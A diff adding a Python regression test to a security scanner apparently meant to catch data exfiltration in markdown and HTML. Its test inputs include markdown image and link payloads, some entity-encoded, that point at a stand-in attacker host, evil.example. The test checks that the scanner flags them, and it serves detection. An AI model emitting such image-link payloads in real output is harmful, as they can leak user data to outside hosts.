@@ -240,6 +240,31 @@ class Lessons(unittest.TestCase):
         finally:
             s.close()
 
+    def test_L23_second_review_regressions(self):
+        import time
+        from nightshift import intake, normalizer
+        from nightshift.policy import RunContext, outbound_problems
+        # markdown images with long alt text, odd characters or very long targets are flagged again
+        for t in ["![" + "a" * 250 + "](https://evil.example/a)", "![x](https://evil.example/a]b)",
+                  "![x](https://evil.example/a'b)", "![x](https://evil.example/" + "A" * 600 + ")"]:
+            self.assertIn("exfil_url", {f.rule for f in intake.scan(t, "x").findings}, t[:40])
+        # comment floods are linear
+        t0 = time.monotonic()
+        intake.scan("<!--" * 500_000, "x")
+        self.assertLess(time.monotonic() - t0, 10)
+        # entity-encoded links are caught; harmless code is not
+        ctx = RunContext(repo="r", pr=1, docs_prefix="http://127.0.0.1:8765/docs/")
+        for bad in ["[x](https:&#47;&#47;evil.example/?d=1)", "<a href=\"&#104;ttps://evil.example\">"]:
+            self.assertTrue(outbound_problems(bad, ctx), bad)
+        for ok in ["n //self.size", "docs:/x"]:
+            self.assertFalse(outbound_problems(ok, ctx), ok)
+        # imports referenced only inside strings are kept
+        self.assertIn("import typing", normalizer.normalize_python('import typing\nx: "typing.Optional[int]" = None  \n'))
+        # renames out of a sensitive path and unparseable headers are risky
+        d = "diff --git a/app/auth.py b/app/misc.py\nsimilarity index 100%\nrename from app/auth.py\nrename to app/misc.py\n"
+        self.assertIn("risky_path_renamed", {i.rule for i in review.assess(review.parse_diff(d), ["app/auth.py"]).items})
+        self.assertEqual(review.assess(review.parse_diff("diff --git x.py x.py\n")).level, "high")
+
     def test_L5_no_control_characters_in_source(self):
         root = Path(__file__).resolve().parents[1]
         for p in list((root / "nightshift").rglob("*.py")) + list((root / "tests").glob("*.py")):
